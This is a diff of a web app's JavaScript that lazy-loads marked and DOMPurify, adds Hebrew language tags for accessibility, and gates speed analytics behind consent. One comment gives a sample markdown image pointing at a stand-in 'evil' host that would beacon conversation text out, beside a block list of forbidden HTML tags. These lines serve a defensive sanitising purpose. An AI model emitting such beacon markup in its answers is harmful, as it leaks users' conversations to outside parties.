@@ -472,13 +472,45 @@ function hasParenthetical(text) {
         });
         ['blur', 'popstate'].forEach((type) => window.addEventListener(type, hideDelayedTooltip));
 
-        if (window.marked && typeof window.marked.setOptions === 'function') {
+        // marked and DOMPurify are not in the page's head: they load through
+        // window.ShelahLibs (index.html) the first time an answer is drawn.
+        let markedConfigured = false;
+        function configureMarked() {
+            if (markedConfigured || !window.marked || typeof window.marked.setOptions !== 'function') return;
+            markedConfigured = true;
             marked.setOptions({
                 gfm: true,
                 breaks: true,
                 mangle: false,
                 headerIds: false,
             });
+        }
+        configureMarked();
+
+        function answerLibsReady() {
+            return Boolean(window.marked && typeof window.marked.parse === 'function'
+                && window.DOMPurify && typeof window.DOMPurify.sanitize === 'function');
+        }
+
+        let answerLibsLoad = null;
+        // Loads marked and DOMPurify (SRI-checked, see index.html). Resolves
+        // true when both are usable, false when either is blocked or down.
+        function ensureAnswerLibs() {
+            if (answerLibsReady()) {
+                configureMarked();
+                return Promise.resolve(true);
+            }
+            if (!window.ShelahLibs) return Promise.resolve(false);
+            if (!answerLibsLoad) {
+                answerLibsLoad = Promise.all([window.ShelahLibs.load('dompurify'), window.ShelahLibs.load('marked')])
+                    .then((loaded) => {
+                        configureMarked();
+                        return loaded.every(Boolean) && answerLibsReady();
+                    })
+                    .catch(() => false)
+                    .finally(() => { answerLibsLoad = null; });
+            }
+            return answerLibsLoad;
         }
 
         function normalizeMarkdownSpacing(markdownText) {
@@ -541,6 +573,13 @@ function hasParenthetical(text) {
         // CSP allows img-src https:, so a model-emitted ![](https://evil/?q=...)
         // would beacon conversation text out. Answers are prose; no embeds/forms.
         const ANSWER_FORBIDDEN_TAGS = ['img', 'picture', 'source', 'video', 'audio', 'form', 'input', 'textarea', 'button', 'select', 'style', 'link', 'meta', 'iframe', 'object', 'embed', 'svg', 'math'];
+
+        // Every path that draws an answer waits here first. A failed load
+        // still renders, as escaped text (renderAnswerMarkdown below).
+        async function renderAnswerMarkdownWhenReady(answerText) {
+            await ensureAnswerLibs();
+            return renderAnswerMarkdown(answerText);
+        }
 
         function renderAnswerMarkdown(answerText) {
             const raw = normalizeMarkdownSpacing(String(answerText || t('shell.no_synthesis_available')));
@@ -2549,6 +2588,9 @@ function hasParenthetical(text) {
 
             const withBreaksAsNewlines = withoutFootnotes.replace(/<br\s*\/?>/gi, '\n');
 
+            // Reader text wants DOMPurify for its emphasis tags; start the
+            // load now so later rows have it.
+            if (!window.DOMPurify) void window.ShelahLibs?.load('dompurify');
             const sanitized = (window.DOMPurify && typeof window.DOMPurify.sanitize === 'function')
                 ? DOMPurify.sanitize(withBreaksAsNewlines, { ALLOWED_TAGS: DISPLAY_SAFE_TAGS, ALLOWED_ATTR: [] })
                 // Without DOMPurify (it loads lazily, so the first reader
@@ -7496,7 +7538,7 @@ function hasParenthetical(text) {
 
         function readerHebrewBlock({ he, translit }) {
             return he
-                ? `<div class="source-he reader-text-he text-start font-hebrew text-2xl lg:text-3xl leading-[1.8] lg:leading-9 py-2" dir="rtl"><p>${he}</p>${translit}</div>`
+                ? `<div class="source-he reader-text-he text-start font-hebrew text-2xl lg:text-3xl leading-[1.8] lg:leading-9 py-2" dir="rtl" lang="he"><p>${he}</p>${translit}</div>`
                 : '';
         }
 
@@ -7529,7 +7571,7 @@ function hasParenthetical(text) {
                 const hebrewLine = he
                     ? `<p>${he}</p>${translit}`
                     : `<p class="text-slate-400 italic text-sm">${t('shell.no_hebrew_text_in_this_segment')}</p>`;
-                return singleColumnTextRow(row, `<div class="source-he reader-text-he text-start font-hebrew text-2xl lg:text-3xl leading-[1.8] lg:leading-9 py-2" dir="rtl">${hebrewLine}</div>`);
+                return singleColumnTextRow(row, `<div class="source-he reader-text-he text-start font-hebrew text-2xl lg:text-3xl leading-[1.8] lg:leading-9 py-2" dir="rtl" lang="he">${hebrewLine}</div>`);
             }
 
             if (layout === 'interleaved') {
@@ -7557,7 +7599,7 @@ function hasParenthetical(text) {
 
             // Only one side has content: render full-width single column
             return singleColumnTextRow(row, he
-                ? `<div class="source-he reader-text-he text-start font-hebrew text-2xl lg:text-3xl leading-[1.8] lg:leading-9 py-2" dir="rtl"><p>${he}</p>${translit}</div>`
+                ? `<div class="source-he reader-text-he text-start font-hebrew text-2xl lg:text-3xl leading-[1.8] lg:leading-9 py-2" dir="rtl" lang="he"><p>${he}</p>${translit}</div>`
                 : `<div class="source-en reader-text-en font-serif leading-relaxed py-2 text-slate-700 text-lg" dir="ltr"><p>${en}</p></div>`);
         }
 
@@ -8081,7 +8123,7 @@ function hasParenthetical(text) {
             if (!displayText) {
                 return `<p class="text-slate-300 italic">${t('shell.no_hebrew_text_in_source')}</p>`;
             }
-            return `<p class="font-hebrew">${escapeDisplayTextPreservingEmphasis(displayText)}</p>${includeTransliteration ? transliterationMarkup(displayText) : ''}`;
+            return `<p class="font-hebrew" lang="he">${escapeDisplayTextPreservingEmphasis(displayText)}</p>${includeTransliteration ? transliterationMarkup(displayText) : ''}`;
         }
 
         function renderEnglishParagraph(rawText = '') {
@@ -8100,7 +8142,7 @@ function hasParenthetical(text) {
             const heHeading = heDisplay ? escapeDisplayTextPreservingEmphasis(heDisplay) : '&nbsp;';
             const enHeading = enDisplay ? escapeDisplayTextPreservingEmphasis(enDisplay) : '&nbsp;';
             const hebrewContent = isHeader
-                ? `<h3 class="font-hebrew text-xl font-bold">${heHeading}</h3>`
+                ? `<h3 class="font-hebrew text-xl font-bold" lang="he">${heHeading}</h3>`
                 : renderHebrewParagraph(heText, true);
             const englishContent = isHeader
                 ? `<h3 class="font-serif text-xl font-bold">${enHeading}</h3>`
@@ -8109,13 +8151,13 @@ function hasParenthetical(text) {
             if (layout === 'interleaved') {
                 return `
                     <div class="prayer-clean-row border-b border-slate-200 last:border-b-0 ${rowPadding}">
-                        <div class="prayer-clean-he text-start" dir="rtl">${hebrewContent}</div>
+                        <div class="prayer-clean-he text-start" dir="rtl" lang="he">${hebrewContent}</div>
                         <div class="prayer-clean-en text-start mt-2" dir="ltr">${englishContent}</div>
                     </div>
                 `;
             }
 
-            const hebrewColumn = `<div class="prayer-clean-he text-start" dir="rtl">${hebrewContent}</div>`;
+            const hebrewColumn = `<div class="prayer-clean-he text-start" dir="rtl" lang="he">${hebrewContent}</div>`;
             const englishColumn = `<div class="prayer-clean-en" dir="ltr">${englishContent}</div>`;
             const columns = layout === 'bilingual-reverse' ? [englishColumn, hebrewColumn] : [hebrewColumn, englishColumn];
 
@@ -8170,7 +8212,7 @@ function hasParenthetical(text) {
             return `
                 <div class="prayer-clean-lines">
                     <div class="prayer-clean-row border-b border-slate-200 last:border-b-0 py-2">
-                        <div class="${lang === 'he' ? 'prayer-clean-he text-start' : 'prayer-clean-en'}" dir="${dir}">
+                        <div class="${lang === 'he' ? 'prayer-clean-he text-start' : 'prayer-clean-en'}" dir="${dir}"${lang === 'he' ? ' lang="he"' : ''}>
                             ${bodyMarkup}
                         </div>
                     </div>
@@ -8187,7 +8229,7 @@ function hasParenthetical(text) {
                     : renderEnglishParagraph(paragraph);
                 return `
                     <div class="prayer-clean-row border-b border-slate-200 last:border-b-0 py-2">
-                        <div class="${lang === 'he' ? 'prayer-clean-he text-start' : 'prayer-clean-en'}" dir="${dir}">${rendered}</div>
+                        <div class="${lang === 'he' ? 'prayer-clean-he text-start' : 'prayer-clean-en'}" dir="${dir}"${lang === 'he' ? ' lang="he"' : ''}>${rendered}</div>
                     </div>
                 `;
             }).join('');
@@ -9914,7 +9956,7 @@ function hasParenthetical(text) {
             const enHeaderRaw = normalizeDisplayTextPreservingEmphasis(line.en || '');
             if (isDuplicateLeadingLine(heHeaderRaw, enHeaderRaw)) return null;
             return {
-                heHtml: `<h3 class="text-xl font-bold font-hebrew mt-8 mb-3 pb-1 border-b border-slate-200">${escapeDisplayTextPreservingEmphasis(heHeaderRaw)}</h3>`,
+                heHtml: `<h3 class="text-xl font-bold font-hebrew mt-8 mb-3 pb-1 border-b border-slate-200" lang="he">${escapeDisplayTextPreservingEmphasis(heHeaderRaw)}</h3>`,
                 enHtml: `<h3 class="text-xl font-bold font-serif mt-8 mb-3 pb-1 border-b border-slate-200">${escapeDisplayTextPreservingEmphasis(enHeaderRaw)}</h3>`,
                 pair: { type: 'header', he: heHeaderRaw, en: enHeaderRaw },
             };
@@ -11526,7 +11568,7 @@ function hasParenthetical(text) {
             return `
                 <div class="text-xs space-y-2">
                     <div><span class="font-bold text-slate-700">${t('shell.reference')}</span> <span class="text-slate-500">${escapeHtml(sidebarReference)}</span></div>
-                    ${data.heTitle ? `<div><span class="font-bold text-slate-700">${t('shell.hebrew')}</span> <span class="font-hebrew text-slate-600">${data.heTitle}</span></div>` : ''}
+                    ${data.heTitle ? `<div><span class="font-bold text-slate-700">${t('shell.hebrew')}</span> <span class="font-hebrew text-slate-600" lang="he">${data.heTitle}</span></div>` : ''}
                     ${categories.length ? `<div><span class="font-bold text-slate-700">${t('shell.category_2')}</span> <span class="text-slate-500">${categoryPath}</span></div>` : ''}
                     ${data.era ? `<div><span class="font-bold text-slate-700">${t('shell.era')}</span> <span class="text-slate-500">${data.era}</span></div>` : ''}
                 </div>`;
@@ -11697,7 +11739,7 @@ function hasParenthetical(text) {
                 } else if (isHebrewMode()) {
                     shown = titleHe;
                 }
-                linkEl.textContent = shown;
+                setHebrewAwareText(linkEl, shown, heTitle);
                 linkEl.title = openTip;
                 linkEl.dataset.onclickArg = ref;
             };
@@ -11718,6 +11760,21 @@ function hasParenthetical(text) {
                 shabbatWeekLink.title = openTip;
                 shabbatWeekLink.dataset.onclickArg = ref;
             }
+        }
+
+        // Sets a link's text; the Hebrew name inside an English/other-language
+        // title ("Bereshit · בראשית") sits in its own lang="he" element so a
+        // screen reader switches voice for it. The text content is unchanged.
+        function setHebrewAwareText(el, text, hebrew) {
+            const at = hebrew && !isHebrewMode() ? text.indexOf(hebrew) : -1;
+            if (at < 0) {
+                el.textContent = text;
+                return;
+            }
+            const bdi = document.createElement('bdi');
+            bdi.lang = 'he';
+            bdi.textContent = hebrew;
+            el.replaceChildren(text.slice(0, at), bdi, text.slice(at + hebrew.length));
         }
 
         async function loadParashaQuickLink(attempt = 0) {
@@ -11879,7 +11936,7 @@ function hasParenthetical(text) {
                         <button data-onclick="readText" data-onclick-arg="${encodedRef}" data-onclick-encoding="uri"
                             dir="${isRtlMode() ? 'rtl' : 'ltr'}"
                             class="${alignClass} p-3 rounded-sm border border-[#ddd4c3] hover:border-[${color}] hover:shadow-xs transition group bg-[#fffaf1]">
-                            <div class="font-hebrew text-lg text-slate-700 group-hover:text-[${color}]">${escapeHtml(hebrewHeading)}</div>
+                            <div class="font-hebrew text-lg text-slate-700 group-hover:text-[${color}]" lang="he">${escapeHtml(hebrewHeading)}</div>
                             <div class="text-xs font-serif text-slate-800 mt-1">${escapeHtml(title)}</div>
                             <div class="text-xs text-slate-500 mt-0.5">${escapeHtml(description)}</div>
                         </button>`;
@@ -14206,6 +14263,14 @@ function hasParenthetical(text) {
             script.src = '/_vercel/insights/script.js';
             script.defer = true;
             document.body.appendChild(script);
+            // Speed Insights is measurement too: it waits for the same consent.
+            if (document.getElementById('vercelSpeedInsightsScript')) return;
+            window.si = window.si || function () { (window.siq = window.siq || []).push(arguments); };
+            const speed = document.createElement('script');
+            speed.id = 'vercelSpeedInsightsScript';
+            speed.src = '/_vercel/speed-insights/script.js';
+            speed.defer = true;
+            document.body.appendChild(speed);
         }
 
         function initAnalyticsConsent() {
